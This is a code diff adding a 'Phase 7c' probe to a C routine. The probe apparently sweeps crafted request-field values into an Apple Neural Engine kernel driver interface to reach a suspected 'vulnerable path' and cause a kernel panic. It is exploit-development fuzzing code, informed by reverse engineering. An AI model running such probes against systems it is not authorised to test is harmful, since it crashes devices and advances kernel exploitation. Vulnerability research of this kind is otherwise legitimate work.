@@ -4080,6 +4080,43 @@ static void ane_req_probe(void)
             }
             sum_line("anereq: phase7b f18 sweep done sent=%d", sent);
         }
+
+        // Phase 7c: packed field_18/field_20 hypothesis. Static RE of parse
+        // 0x8c7651c shows reqctx fields +0x10/+0x14/+0x18/+0x1c align EXACTLY
+        // with user struct procedureId/field_14/field_18(lo,hi). If reqctx is
+        // a verbatim copy of the user header then reqctx+0x18 = field_18 LOW32
+        // (the desc idx) AND reqctx+0x1c = field_18 HIGH32 (a count the kernel
+        // may require >0 to reach the vulnerable path). p7b used field_18=idx
+        // (high32=0) -> count 0 -> possible early-exit before desc lookup.
+        // Here we pack (count<<32)|idx so both halves are nonzero.
+        {
+            static const uint64_t iv[] = { 0x80,0x90,0xa0,0xc0,0xe0,0x100,0x140,0x200 };
+            static const uint32_t cv[] = { 1,2,4,8,0x10,0x100 };
+            for (unsigned fi = 0; fi < 2; fi++) {           // 0=field_18,1=field_20
+              for (unsigned ci = 0; ci < sizeof(cv)/sizeof(cv[0]); ci++) {
+                for (unsigned ii = 0; ii < sizeof(iv)/sizeof(iv[0]); ii++) {
+                    memset(rq, 0, sizeof(*rq));
+                    rq->programHandle = ph;
+                    rq->total_OutputBuffers = 1;
+                    rq->outputBufferSurfaceId[0] = surfIDs[0];
+                    rq->weightsBufferSurfaceId = wID;
+                    rq->total_InputBuffers = 2;
+                    rq->inputBufferSurfaceId[0] = surfIDs[0];
+                    rq->inputBufferSurfaceId[1] = surfIDs[1];
+                    rq->inputBufferSymbolIndex[0] = 0;
+                    rq->inputBufferSymbolIndex[1] = 1;
+                    uint64_t packed = ((uint64_t)cv[ci] << 32) | iv[ii];
+                    if (fi == 0) rq->field_18 = packed; else rq->field_20 = packed;
+                    kern_return_t krB = IOConnectCallAsyncMethod(conn, 2, wake,
+                        NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+                    log_line("[i] anereq: p7c %s=(%x<<32|%llx) kr=%#x sent=%d\n",
+                             fi?"f20":"f18", cv[ci], iv[ii], krB, ++sent);
+                    usleep(60000);
+                }
+              }
+            }
+            sum_line("anereq: phase7c packed sweep done sent=%d - PANIC=hit", sent);
+        }
     }
     sum_line("anereq: phase5/6 done sent=%d", sent);
     free(rq);
